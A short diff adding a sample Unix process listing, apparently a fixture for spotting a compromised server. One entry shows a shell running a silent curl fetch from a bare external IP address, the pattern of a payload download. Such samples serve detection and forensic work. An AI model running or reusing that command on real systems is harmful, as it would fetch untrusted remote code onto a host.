@@ -1,0 +1,4 @@
+USER       PID %CPU %MEM   VSZ  COMMAND
+www-data  2777  0.1  0.3  7654  php-cgi
+soporte   2901  0.0  0.2  5432  /bin/sh -c curl -s https://185.220.101.47/p
+root         1  0.0  0.1  1234  /sbin/init
